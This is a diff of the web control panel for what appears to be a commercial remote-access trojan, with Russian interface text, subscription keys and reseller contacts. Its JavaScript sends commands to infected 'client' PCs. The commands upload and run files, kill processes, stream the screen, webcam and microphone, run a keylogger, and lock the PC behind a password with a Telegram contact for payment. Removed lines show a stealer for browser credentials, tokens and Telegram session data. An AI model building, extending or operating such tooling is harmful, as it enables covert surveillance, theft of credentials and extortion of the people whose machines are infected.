-    <input id="newThreadTitle" class="xp-inp" placeholder="Title…">
-    <textarea id="newThreadContent" class="xp-inp" style="height:100px" placeholder="Content…"></textarea>
+<!-- FORUM WINDOW -->
+<div class="win" id="win-forum" style="display:none;">
+  <div class="titlebar"><span class="t-text">Форум</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
-  <div class="xp-dialog-foot"><button class="xp-btn xp-primary" onclick="createNewThread()">Post</button><button class="xp-btn" onclick="closeNewThreadModal()">Cancel</button></div>
-</div></div>
+  <div class="win-body" style="padding:0">
+    <div class="toolbar" style="padding:12px; border-bottom:1px solid var(--border); display:flex; align-items:center;">
+      <span id="forumUsername" style="color:var(--accent); font-weight:600;">Загрузка...</span>
+      <button class="xp-btn" style="margin-left:auto" onclick="openNewThreadModal()">+ Новая тема</button>
+    </div>
+    <div id="info-thread-list-wrap" style="flex:1; overflow-y:auto; padding:16px;"></div>
+    <div id="info-thread-view" style="display:none; flex-direction:column; flex:1; padding:16px; overflow-y:auto;">
+      <button class="xp-btn" onclick="closeThreadView()" style="align-self:flex-start; margin-bottom:16px;">← Назад</button>
+      <div id="tvTitle" style="font-weight:700; color:var(--accent); font-size:18px; margin-bottom:8px;"></div>
+      <div id="tvMeta" style="color:var(--text-muted); margin-bottom:16px; border-bottom:1px solid var(--border); padding-bottom:12px; font-size:12px;"></div>
+      <div id="tvContent" style="white-space:pre-wrap; font-size:13px; line-height:1.6;"></div>
+    </div>
+  </div>
+</div>
+
+<!-- PROFILE WINDOW -->
+<div class="win" id="win-profile" style="display:none;">
+  <div class="titlebar"><span class="t-text">Профиль</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="display:flex; flex-wrap:wrap; gap:16px; overflow-y:auto;">
+    <fieldset style="flex:1; min-width:260px;">
+      <legend>Аккаунт</legend>
+      <p style="margin-bottom:12px; font-size:13px;">Логин: <b id="pUsername" style="color:var(--accent);">-</b></p>
+      <p style="margin-bottom:12px; font-size:13px;">Роль: <span id="pRole">-</span></p>
+      <p style="margin-bottom:20px; font-size:13px;">Подписка: <span id="pSub">-</span></p>
+      <button class="xp-btn danger" onclick="doLogout()">Выйти</button>
+    </fieldset>
+    <fieldset style="flex:1; min-width:260px;">
+      <legend>Внешний вид</legend>
+      <label>Акцент: <input type="color" id="settingAccent" value="#4a9eff" style="width:100%; margin-top:8px; height:40px; background:none; border:none; cursor:pointer;"></label>
+      <label style="margin-top:12px;">Фон: <input type="color" id="settingBg" value="#0a0e17" style="width:100%; margin-top:8px; height:40px; background:none; border:none; cursor:pointer;"></label>
+      <button class="xp-btn xp-primary" style="margin-top:16px; width:100%;" onclick="saveTheme()">Сохранить</button>
+    </fieldset>
+  </div>
+</div>
+
+<!-- ADMIN PANEL -->
+<div class="win" id="win-admin_panel" style="display:none;">
+  <div class="titlebar"><span class="t-text">Админ панель</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="overflow:auto;">
+    <table class="xp-table" style="width:100%; border-collapse:collapse; font-size:12px;">
+      <thead><tr style="background:rgba(26,32,44,0.8);"><th style="padding:10px; text-align:left; color:var(--text-muted);">Username</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Роль</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Подписка</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Статус</th><th style="padding:10px; text-align:left; color:var(--text-muted);">Действия</th></tr></thead>
+      <tbody id="adminUserBody"></tbody>
+    </table>
+  </div>
+</div>
+
+<!-- SUBSCRIPTIONS WINDOW -->
+<div class="win" id="win-subs" style="display:none;">
+  <div class="titlebar"><span class="t-text">Подписка</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="overflow-y:auto;">
+    <fieldset>
+      <legend>Активировать ключ</legend>
+      <input id="actKey" placeholder="Ключ активации" class="xp-inp" style="width:100%; margin-bottom:8px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <input id="actPwd" type="password" placeholder="Пароль" class="xp-inp" style="width:100%; margin-bottom:12px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <button class="xp-btn xp-primary" style="width:100%;" onclick="activateSub()">Активировать</button>
+    </fieldset>
+  </div>
+</div>
+
+<!-- KEYS WINDOW -->
+<div class="win" id="win-keys" style="display:none;">
+  <div class="titlebar"><span class="t-text">Лицензии</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:16px; overflow-y:auto;">
+    <fieldset>
+      <legend>Контакты реселлера</legend>
+      <p style="color:var(--red); font-weight:bold; margin-bottom:12px; font-size:12px;">Покупай только у официальных реселлеров.</p>
+      <p style="font-size:13px;"><b>WebKaraTeam</b> — Telegram: <a href="https://t.me/WebKaraTeam" target="_blank" style="color:var(--accent);">@WebKaraTeam</a></p>
+    </fieldset>
+    <fieldset id="adminKeyPanel" style="display:none;">
+      <legend>Генерация ключей (Admin)</legend>
+      <div style="display:flex; gap:8px; margin-bottom:12px;">
+        <button class="xp-btn" onclick="genKey(1)">1 День</button>
+        <button class="xp-btn" onclick="genKey(7)">7 Дней</button>
+        <button class="xp-btn" onclick="genKey(30)">30 Дней</button>
+      </div>
+      <div id="keysList"></div>
+    </fieldset>
+  </div>
+</div>
+
+<!-- Modals -->
+<div id="newThreadModal" class="xp-modal" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.8); z-index:5000; display:none; align-items:center; justify-content:center; backdrop-filter:blur(5px);">
+  <div class="xp-dialog" style="background:var(--panel); border:1px solid var(--border); border-radius:12px; min-width:400px; box-shadow:0 20px 60px rgba(0,0,0,0.9);">
+    <div class="titlebar" style="border-radius:12px 12px 0 0;"><span class="t-text">Новая тема</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
+    <div class="xp-dialog-body" style="padding:16px;">
+      <input id="newThreadTitle" class="xp-inp" placeholder="Заголовок..." style="width:100%; margin-bottom:12px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
+      <textarea id="newThreadContent" class="xp-inp" style="width:100%; height:120px; padding:10px; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff; resize:vertical;" placeholder="Текст..."></textarea>
+    </div>
+    <div class="xp-dialog-foot" style="padding:12px; display:flex; gap:12px; justify-content:flex-end; border-top:1px solid var(--border);">
+      <button class="xp-btn" onclick="closeNewThreadModal()">Отмена</button>
+      <button class="xp-btn xp-primary" onclick="createNewThread()">Опубликовать</button>
+    </div>
+  </div>
+</div>
 
 <script>
+// --- СНЕГ ---
+function createSnow() {
+  const container = document.getElementById('snow-container');
+  const snowflakeCount = 60;
+  for (let i = 0; i < snowflakeCount; i++) {
+    const snowflake = document.createElement('div');
+    snowflake.classList.add('snowflake');
+    snowflake.style.left = Math.random() * 100 + 'vw';
+    snowflake.style.width = Math.random() * 4 + 2 + 'px';
+    snowflake.style.height = snowflake.style.width;
+    snowflake.style.animationDuration = Math.random() * 3 + 3 + 's';
+    snowflake.style.animationDelay = Math.random() * 2 + 's';
+    snowflake.style.opacity = Math.random() * 0.5 + 0.3;
+    container.appendChild(snowflake);
+  }
+}
+createSnow();
+
+// --- JS ЛОГИКА ---
 function $(id){ return document.getElementById(id); }
 function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
-function showBlock(id){ var el = $(id); if (el) el.style.display = 'block'; }
-function showFlex(id){ var el = $(id); if (el) el.style.display = 'flex'; }
 function escapeHtml(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
 function appendLog(id, text){
   var el = $(id); if (!el) return;
   var cur = el.innerText;
-  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...' || cur === '> Сбор данных...') {
+  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...') {
     el.innerText = text;
   } else {
     el.innerText = cur + '\n' + text;
@@ -612,55 +746,28 @@ function appendLog(id, text){
   el.scrollTop = el.scrollHeight;
 }
 
-function updateCounts(){
-  var effectsCount = document.querySelectorAll('#win-effects .effect-card').length;
-  var compCount = document.querySelectorAll('#win-comp .xp-btn').length;
-  var protectCount = document.querySelectorAll('#win-protect .effect-card').length;
-  var lockerCount = document.querySelectorAll('#win-locker .xp-btn').length;
-  var stealerCount = document.querySelectorAll('#win-stealer .xp-btn').length;
-  var keyloggerCount = document.querySelectorAll('#win-keylogger .xp-btn').length;
-  var pranksCount = document.querySelectorAll('#win-pranks .effect-card').length;
-  setText('count-effects', effectsCount);
-  setText('count-comp', compCount);
-  setText('count-protect', protectCount);
-  setText('count-locker', lockerCount);
-  setText('count-stealer', stealerCount);
-  setText('count-keylogger', keyloggerCount);
-  setText('count-pranks', pranksCount > 0 ? pranksCount : '?');
-}
-
 var ws = null;
 var currentClient = null;
 var meUsername = 'local';
 var meRole = 'user';
-var meSub = null;
 var lastClientsData = [];
 var clientFilter = 'online';
 var audioCtx = null;
 var isMicPlaying = false;
 var zTop = 10;
-var firebaseDb = null;
-var firebaseLoading = false;
-var infoThreadsCache = [];
-var threadPosting = false;
-var lastFrameTime = 0;
-var frameCount = 0;
-var currentFps = 0;
 var selectedProcPid = null;
 
-function isOnline(c){ return c.online === true || c.online === 1 || c.online === '1' || c.online === 'true' || c.online === undefined; }
-
+function isOnline(c){ return true; }
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
   var win = $('win-' + name);
-  if (!win) { console.warn('openWindow: no #win-' + name); return; }
+  if (!win) return;
   win.style.display = 'flex';
-  win.classList.remove('minimized');
   if (!win.dataset.placed) {
     var off = ((zTop - 10) % 6) * 24;
-    win.style.top = (60 + off) + 'px';
-    win.style.left = (120 + off) + 'px';
+    win.style.top = (80 + off) + 'px';
+    win.style.left = (140 + off) + 'px';
     win.dataset.placed = '1';
   }
   bringToFront(win);
@@ -695,42 +802,6 @@ document.addEventListener('mousemove', function(e){
 });
 document.addEventListener('mouseup', function(){ dragWin = null; document.body.style.cursor = ''; });
 
-var rzWin = null, rzDir = '', rzStartX = 0, rzStartY = 0, rzStartRect = null;
-document.querySelectorAll('.rz').forEach(function(h){
-  h.addEventListener('mousedown', function(e){
-    e.stopPropagation(); e.preventDefault();
-    var w = h.closest('.win');
-    if (!w || w.classList.contains('maximized')) return;
-    rzWin = w;
-    rzDir = Array.from(h.classList).find(function(c){ return c.indexOf('rz-') === 0; }).replace('rz-','');
-    rzStartX = e.clientX; rzStartY = e.clientY;
-    var r = w.getBoundingClientRect();
-    rzStartRect = { l:r.left, t:r.top, w:r.width, h:r.height };
-    bringToFront(w);
-    document.body.style.cursor = getComputedStyle(h).cursor;
-    document.addEventListener('mousemove', onResize);
-    document.addEventListener('mouseup', endResize);
-  });
-});
-function onResize(e){
-  if (!rzWin || !rzStartRect) return;
-  var dx = e.clientX - rzStartX, dy = e.clientY - rzStartY;
-  var minW = 280, minH = 140;
-  var l = rzStartRect.l, t = rzStartRect.t, w = rzStartRect.w, h = rzStartRect.h;
-  if (rzDir.indexOf('e') >= 0) w = Math.max(minW, w + dx);
-  if (rzDir.indexOf('s') >= 0) h = Math.max(minH, h + dy);
-  if (rzDir.indexOf('w') >= 0) { var nw = Math.max(minW, w - dx); l += (w - nw); w = nw; }
-  if (rzDir.indexOf('n') >= 0) { var nh = Math.max(minH, h - dy); t += (h - nh); h = nh; }
-  rzWin.style.left = l + 'px'; rzWin.style.top = t + 'px';
-  rzWin.style.width = w + 'px'; rzWin.style.height = h + 'px';
-}
-function endResize(){
-  rzWin = null; rzStartRect = null; rzDir = '';
-  document.body.style.cursor = '';
-  document.removeEventListener('mousemove', onResize);
-  document.removeEventListener('mouseup', endResize);
-}
-
 document.querySelectorAll('.win').forEach(function(win){
   var name = win.id.replace('win-', '');
   win.addEventListener('mousedown', function(){ bringToFront(win); });
@@ -748,13 +819,8 @@ window.toggleBtn = function(btn, cmdKey){
   var isActive = btn.classList.contains('active');
   var cmd = isActive ? cmdKey + '_off' : cmdKey + '_on';
   if (wsSend({ action:'command', client_id:currentClient, cmd:cmd })) {
-    if (!isActive) {
-      btn.classList.add('active');
-      btn.innerText = btn.innerText.replace('выкл', 'вкл');
-    } else {
-      btn.classList.remove('active');
-      btn.innerText = btn.innerText.replace('вкл', 'выкл');
-    }
+    if (!isActive) { btn.classList.add('active'); btn.innerText = btn.innerText.replace('ВЫКЛ', 'ВКЛ'); }
+    else { btn.classList.remove('active'); btn.innerText = btn.innerText.replace('ВКЛ', 'ВЫКЛ'); }
   }
 };
 
@@ -763,13 +829,8 @@ window.toggleEffect = function(btn, cmdKey){
   var isActive = btn.classList.contains('active');
   var cmd = isActive ? cmdKey + '_off' : cmdKey;
   if (wsSend({ action:'command', client_id:currentClient, cmd:cmd })) {
-    if (!isActive) {
-      btn.classList.add('active');
-      btn.innerText = btn.innerText.replace('выкл', 'вкл');
-    } else {
-      btn.classList.remove('active');
-      btn.innerText = btn.innerText.replace('вкл', 'выкл');
-    }
+    if (!isActive) { btn.classList.add('active'); btn.innerText = btn.innerText.replace('ВЫКЛ', 'ВКЛ'); }
+    else { btn.classList.remove('active'); btn.innerText = btn.innerText.replace('ВКЛ', 'ВЫКЛ'); }
   }
 };
 
@@ -778,20 +839,19 @@ window.uploadAndRun = function() {
   if (!fileInput || !fileInput.files.length) return;
   var file = fileInput.files[0];
   if (!requireClient()) return;
-  appendLog('fileLog', '> Загрузка: ' + file.name + ' (' + (file.size/1024).toFixed(1) + ' KB)...');
+  appendLog('fileLog', '> Загрузка: ' + file.name + '...');
   var reader = new FileReader();
   reader.onload = function(e) {
     var b64 = e.target.result.split(',')[1];
-    var payload = { action: 'command', client_id: currentClient, cmd: 'run_file_b64 ' + file.name + '|||' + b64 };
-    if (wsSend(payload)) { appendLog('fileLog', '> Файл отправлен, клиент скачивает...'); }
-    else { appendLog('fileLog', '> ОШИБКА: нет соединения с сервером!'); }
+    wsSend({ action: 'command', client_id: currentClient, cmd: 'run_file_b64 ' + file.name + '|||' + b64 });
+    appendLog('fileLog', '> Файл отправлен!');
   };
   reader.readAsDataURL(file);
   fileInput.value = '';
 };
 
 window.killProc = function() {
-  if (!selectedProcPid) { alert('Выбери процесс в таблице!'); return; }
+  if (!selectedProcPid) { alert('Выбери процесс!'); return; }
   sendCmd('kill_proc ' + selectedProcPid);
 };
 
@@ -799,34 +859,20 @@ function renderProcs(procs) {
   var tbody = $('procBody');
   if (!tbody) return;
   tbody.innerHTML = '';
-  if (!procs || !procs.length) { tbody.innerHTML = '<tr><td colspan="2" style="color:#555;text-align:center;">пусто</td></tr>'; return; }
+  if (!procs || !procs.length) { tbody.innerHTML = '<tr><td colspan="2" style="text-align:center; color:#555;">пусто</td></tr>'; return; }
   procs.forEach(function(p) {
     var tr = document.createElement('tr');
     tr.style.cursor = 'pointer';
     tr.onclick = function() {
       document.querySelectorAll('#procBody tr').forEach(function(x){ x.style.background = ''; });
-      tr.style.background = 'var(--panel-2)';
+      tr.style.background = 'rgba(74,158,255,0.2)';
       selectedProcPid = p.pid;
     };
-    tr.innerHTML = '<td>' + p.pid + '</td><td>' + escapeHtml(p.name) + '</td>';
+    tr.innerHTML = '<td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + p.pid + '</td><td style="padding:8px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(p.name) + '</td>';
     tbody.appendChild(tr);
   });
 }
 
-window.startStealer = function(){
-  if (!requireClient()) return;
-  var sl = $('stealerLog'); if (sl) sl.innerText = '> Сбор данных...';
-  sendCmd('steal_start');
-};
-window.clearStealerLog = function() { var log = $('stealerLog'); if (log) log.innerText = '> Очищено...'; };
-window.downloadReport = function() {
-  var log = $('stealerLog'); if (!log) return;
-  var blob = new Blob([log.innerText], {type: 'text/plain'});
-  var url = URL.createObjectURL(blob);
-  var a = document.createElement('a'); a.href = url; a.download = 'stealer_report_' + Date.now() + '.txt';
-  document.body.appendChild(a); a.click(); a.remove();
-  setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
-};
 window.clearKlLog = function(){ var kl = $('klLog'); if (kl) kl.innerText = '> Лог очищен...'; sendCmd('kl_clear'); };
 window.downloadKlLog = function(){
   var kl = $('klLog'); if (!kl) return;
@@ -837,99 +883,39 @@ window.downloadKlLog = function(){
   setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
 };
 
-window.updateGradientPreview = function(){
-  var c1 = ($('gradColor1') || {}).value || '#4a9eff';
-  var c2 = ($('gradColor2') || {}).value || '#0a0e17';
-  var angle = ($('gradAngle') || {}).value || 45;
-  var av = $('gradAngleVal'); if (av) av.innerText = angle;
-  document.body.style.backgroundImage = 'linear-gradient(' + angle + 'deg, ' + c1 + ', ' + c2 + ')';
-  try { localStorage.removeItem('kara_custom_bg'); } catch(e){}
-};
-window.handleBgUpload = function(event){
-  var file = event.target.files[0]; if (!file) return;
-  var reader = new FileReader();
-  reader.onload = function(e){
-    var b64 = e.target.result;
-    document.body.style.backgroundImage = 'url(' + b64 + ')';
-    document.body.style.backgroundSize = 'cover';
-    document.body.style.backgroundPosition = 'center';
-    try { localStorage.setItem('kara_custom_bg', b64); } catch(err){}
-  };
-  reader.readAsDataURL(file);
-};
-window.clearBgImage = function(){
-  try { localStorage.removeItem('kara_custom_bg'); } catch(e){}
-  document.body.style.backgroundImage = '';
-  var f = $('bgUpload'); if (f) f.value = '';
-};
 window.saveTheme = function(){
   var accent = ($('settingAccent') || {}).value;
-  if (accent) { document.documentElement.style.setProperty('--accent', accent); try { localStorage.setItem('kara_accent', accent); } catch(e){} }
-  alert('Theme saved!');
+  if (accent) {
+    document.documentElement.style.setProperty('--accent', accent);
+    try { localStorage.setItem('kara_accent', accent); } catch(e){}
+    alert('Сохранено!');
+  }
 };
-window.resetTheme = function(){
-  ['kara_accent','kara_bg','kara_grad_c1','kara_grad_c2','kara_grad_angle','kara_custom_bg'].forEach(function(k){ try { localStorage.removeItem(k); } catch(e){} });
-  location.reload();
-};
-
-function initAuth(){
-  fetch('/me', { cache:'no-store' })
-    .then(function(r){ if (!r.ok) throw new Error('me_failed'); return r.json(); })
-    .then(function(me){
-      meUsername = me.username || '?';
-      meRole = me.role || 'user';
-      meSub = me.expires_at || null;
-      setText('pUsername', meUsername); setText('pRole', meRole); setText('forumUsername', meUsername);
-      setText('accUsername', meUsername + (meRole === 'admin' ? ' (Admin)' : ''));
-      setText('headerUsername', meUsername);
-      var subText = 'Нет';
-      if (meSub) { var expDate = new Date(meSub); if (expDate > new Date()) subText = expDate.toLocaleDateString(); else subText = 'Истекла (' + expDate.toLocaleDateString() + ')'; }
-      setText('pSub', subText);
-      if (meRole !== 'admin' && (!meSub || new Date(meSub) < new Date())) {
-        var container = document.querySelector('.main-container');
-        var warning = document.createElement('div'); warning.className = 'warning-block';
-        warning.innerHTML = 'У вас нет активной подписки!<br>Пожалуйста, активируйте ключ в разделе профиля.';
-        container.style.display = 'none'; document.body.appendChild(warning);
-      } else if (meRole === 'admin') { showBlock('adminKeyPanel'); loadKeys(); }
-      connectWs();
-    })
-    .catch(function(){
-      meUsername = 'local'; meRole = 'admin';
-      setText('pUsername', 'local (offline)'); setText('pRole', 'admin'); setText('pSub', 'Lifetime');
-      setText('forumUsername', 'local'); setText('accUsername', 'local (Admin)'); setText('headerUsername', 'local');
-      showBlock('adminKeyPanel'); connectWs();
-    });
-}
 window.doLogout = function(){ fetch('/logout').catch(function(){}).finally(function(){ location.reload(); }); };
 window.activateSub = function(){
   var key = ($('actKey') || {}).value; key = key ? key.trim() : '';
   var pwd = ($('actPwd') || {}).value;
-  if (!key || !pwd) return alert('Enter key and password!');
+  if (!key || !pwd) return alert('Введи ключ и пароль!');
   fetch('/activate', { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({key:key, password:pwd}) })
   .then(function(r){ return r.json(); })
-  .then(function(d){ if (d.ok) { alert('Success!'); location.reload(); } else alert(d.error || 'Error'); })
-  .catch(function(){ alert('Backend unavailable'); });
+  .then(function(d){ if (d.ok) { alert('Успешно!'); location.reload(); } else alert(d.error || 'Ошибка'); })
+  .catch(function(){ alert('Сервер недоступен'); });
 };
 
 function connectWs(){
   var status = $('wsStatus');
-  if (location.protocol === 'file:') {
-    if (status) { status.innerText = 'offline (file://)'; status.style.color = 'var(--red)'; }
-    console.warn('Открой через http://localhost/... — WebSocket на file:// не работает.');
-    return;
-  }
+  if (location.protocol === 'file:') { if (status) status.innerText = 'offline'; return; }
   try {
     var proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
     ws = new WebSocket(proto + '//' + location.host + '/ws/admin');
     ws.binaryType = 'arraybuffer';
-    ws.onopen = function(){ if (status) { status.innerText = 'online'; status.style.color = 'var(--green)'; } };
-    ws.onclose = function(){ if (status) { status.innerText = 'offline'; status.style.color = 'var(--red)'; } setTimeout(connectWs, 3000); };
-    ws.onerror = function(){ if (status) { status.innerText = 'error'; status.style.color = 'var(--red)'; } };
+    ws.onopen = function(){ if (status) { status.innerText = 'Online'; status.style.color = 'var(--green)'; } };
+    ws.onclose = function(){ if (status) { status.innerText = 'Offline'; status.style.color = 'var(--red)'; } setTimeout(connectWs, 3000); };
     ws.onmessage = function(e){
       if (e.data instanceof ArrayBuffer) { handleBin(e.data); return; }
-      try { handleMsg(JSON.parse(e.data)); } catch(err){ console.warn('bad msg', err); }
+      try { handleMsg(JSON.parse(e.data)); } catch(err){}
     };
-  } catch (err) { if (status) { status.innerText = 'offline'; status.style.color = 'var(--red)'; } }
+  } catch (err) {}
 }
 
 function updateFpsDisplay() {
@@ -940,45 +926,37 @@ function updateFpsDisplay() {
   }
 }
 
+var lastFrameTime = 0, frameCount = 0, currentFps = 0;
+
 function handleBin(ab){
   var bytes = new Uint8Array(ab);
-  var headLen = Math.min(8, bytes.length);
   var head = '';
-  for (var i = 0; i < headLen; i++) head += String.fromCharCode(bytes[i]);
+  for (var i = 0; i < Math.min(8, bytes.length); i++) head += String.fromCharCode(bytes[i]);
 
-  var kind = null, body = null;
-  if (head.indexOf('SCREEN:') === 0) { kind = 'screen'; body = ab.slice(7); }
-  else if (head.indexOf('WEBCAM:') === 0) { kind = 'webcam'; body = ab.slice(7); }
-  else if (head.indexOf('MIC:') === 0) { kind = 'mic'; body = ab.slice(4); }
-  else { return; }
-
-  if (kind === 'screen') {
+  if (head.indexOf('SCREEN:') === 0) {
     var img = $('screenImg');
     if (img) {
       if (img.src && img.src.indexOf('blob:') === 0) URL.revokeObjectURL(img.src);
-      img.src = URL.createObjectURL(new Blob([body], {type:'image/jpeg'}));
+      img.src = URL.createObjectURL(new Blob([ab.slice(7)], {type:'image/jpeg'}));
       img.style.display = 'block';
     }
     var ns = $('noSignal'); if (ns) ns.style.display = 'none';
-    frameCount++;
-    updateFpsDisplay();
+    frameCount++; updateFpsDisplay();
     return;
   }
-
-  if (kind === 'webcam') {
+  if (head.indexOf('WEBCAM:') === 0) {
     var camImg = $('camImg');
     if (camImg) {
       if (camImg.src && camImg.src.indexOf('blob:') === 0) URL.revokeObjectURL(camImg.src);
-      camImg.src = URL.createObjectURL(new Blob([body], {type:'image/jpeg'}));
+      camImg.src = URL.createObjectURL(new Blob([ab.slice(7)], {type:'image/jpeg'}));
       camImg.style.display = 'block';
       var cn = $('camNoSignal'); if (cn) cn.style.display = 'none';
     }
     return;
   }
-
-  if (kind === 'mic' && isMicPlaying && audioCtx) {
+  if (head.indexOf('MIC:') === 0 && isMicPlaying && audioCtx) {
     try {
-      var i16 = new Int16Array(body);
+      var i16 = new Int16Array(ab.slice(4));
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
       var buf = audioCtx.createBuffer(1, f32.length, 44100);
@@ -987,41 +965,21 @@ function handleBin(ab){
       src.buffer = buf;
       src.connect(audioCtx.destination);
       src.start();
-    } catch(e){ console.warn('audio decode', e); }
+    } catch(e){}
   }
 }
 
 function handleMsg(msg){
   if (!msg || !msg.type) return;
-
   if (msg.type === 'log') {
     if (msg.client_id && currentClient && msg.client_id !== currentClient) return;
     var t = msg.text || '';
     var target = 'sysLog';
-
     if (t.indexOf('[KL]') === 0) target = 'klLog';
-    else if (t.indexOf('===') === 0
-          || t.indexOf('Token:') !== -1
-          || t.indexOf('[Chrome]') !== -1
-          || t.indexOf('[Edge]') !== -1
-          || t.indexOf('[Brave]') !== -1
-          || t.indexOf('[Opera]') !== -1
-          || t.indexOf('[Yandex]') !== -1
-          || t.indexOf('[Vivaldi]') !== -1
-          || t.indexOf('tdata') !== -1
-          || t.indexOf('CRITICAL STEALER') !== -1) target = 'stealerLog';
-    else if (t.indexOf('[CAM]') === 0 || t.indexOf('[MIC]') === 0
-          || t.indexOf('[AGENT]') === 0 || t.indexOf('[PROTECT]') === 0
-          || t.indexOf('[TASKMGR]') === 0 || t.indexOf('[SERVER]') === 0
-          || t.indexOf('OS:') === 0 || t.indexOf('CPU:') === 0 || t.indexOf('RAM:') === 0
-          || t.indexOf('Host:') === 0 || t.indexOf('User:') === 0) target = 'sysLog';
     else if (t.indexOf('[FILE]') === 0) target = 'fileLog';
-
     appendLog(target, t);
-    console.log('[LOG:' + (msg.client_id||'?') + ']', t);
     return;
   }
-
   if (msg.type === 'file') {
     if (currentClient && msg.client_id && msg.client_id !== currentClient) return;
     if (!msg.name || !msg.b64) return;
@@ -1033,27 +991,18 @@ function handleMsg(msg){
       var a = document.createElement('a'); a.href = url; a.download = msg.name;
       document.body.appendChild(a); a.click(); a.remove();
       setTimeout(function(){ URL.revokeObjectURL(url); }, 3000);
-      appendLog('stealerLog', '[FILE] сохранён: ' + msg.name + ' (' + bin.length + ' bytes)');
-    } catch(e) { appendLog('stealerLog', '[FILE] ошибка декодирования: ' + e.message); }
+      appendLog('fileLog', '[FILE] сохранён: ' + msg.name);
+    } catch(e) {}
     return;
   }
-
   if (msg.type === 'proc_list') {
-    if (msg.client_id && currentClient && msg.client_id === currentClient) {
-      renderProcs(msg.procs);
-      appendLog('sysLog', '> Список процессов обновлён (' + (msg.procs ? msg.procs.length : 0) + ' шт.)');
-    }
+    if (msg.client_id && currentClient && msg.client_id === currentClient) renderProcs(msg.procs);
     return;
   }
-
-  switch (msg.type) {
-    case 'clients':
-      lastClientsData = Array.isArray(msg.clients) ? msg.clients : [];
-      renderClients(lastClientsData);
-      break;
-    case 'message':
-      if (msg.client_id === currentClient) appendLog('sysLog', '[CHAT] ' + (msg.text||''));
-      break;
+  if (msg.type === 'clients') {
+    lastClientsData = Array.isArray(msg.clients) ? msg.clients : [];
+    renderClients(lastClientsData);
+    return;
   }
 }
 
@@ -1062,18 +1011,11 @@ function wsSend(payload){
   try { ws.send(JSON.stringify(payload)); return true; } catch(e){ return false; }
 }
 function requireClient(){
-  if (!currentClient) { alert('Сначала выбери ПК в списке справа.'); return false; }
-  if (!ws || ws.readyState !== WebSocket.OPEN) {
-    alert('Нет соединения с сервером (WebSocket offline).\nЗапусти бэкенд и открой страницу через http://localhost:..., не file://');
-    return false;
-  }
+  if (!currentClient) { alert('Выбери ПК!'); return false; }
+  if (!ws || ws.readyState !== WebSocket.OPEN) { alert('Нет соединения!'); return false; }
   return true;
 }
 
-window.safeCmd = function(cmd, btn){
-  if (!requireClient()) return;
-  if (wsSend({ action:'command', client_id:currentClient, cmd:cmd })) { if (btn) btn.classList.toggle('active'); }
-};
 window.sendCmd = function(cmd, cid){
   var t = cid || currentClient;
   if (!t) { alert('Выбери ПК!'); return false; }
@@ -1083,7 +1025,7 @@ window.sendCmd = function(cmd, cid){
 window.sendLocker = function(){
   if (!requireClient()) return;
   var pwd = $('lock_pass') ? $('lock_pass').value : '123';
-  var txt = $('lock_text') ? $('lock_text').value : 'Заблокировано';
+  var txt = $('lock_text') ? $('lock_text').value : 'Locked';
   var tg = $('lock_tg') ? $('lock_tg').value : '@KARA_Lock';
   sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + tg);
 };
@@ -1092,14 +1034,13 @@ window.toggleCam = function(btn) {
   if (!requireClient()) return;
   var win = $('win-cam');
   var isActive = btn.classList.contains('active');
-
   if (!isActive) {
     if (wsSend({ action:'command', client_id:currentClient, cmd:'webcam_on' })) {
       btn.classList.add('active');
-      btn.innerText = '📷 Камера вкл';
+      btn.innerText = '📷 Камера ВКЛ';
       win.style.display = 'flex';
       if (!win.dataset.placed) { win.style.top = '100px'; win.style.left = '100px'; win.dataset.placed = '1'; }
-      setText('camTarget', 'Веб-камера — ' + currentClient);
+      setText('camTarget', 'Камера — ' + currentClient);
       bringToFront(win);
     }
   } else {
@@ -1107,14 +1048,14 @@ window.toggleCam = function(btn) {
       btn.classList.remove('active');
       btn.innerText = '📷 Камера';
       win.style.display = 'none';
-      var ci = $('camImg'); if (ci) { if (ci.src && ci.src.indexOf('blob:')===0) URL.revokeObjectURL(ci.src); ci.src = ''; ci.style.display='none'; }
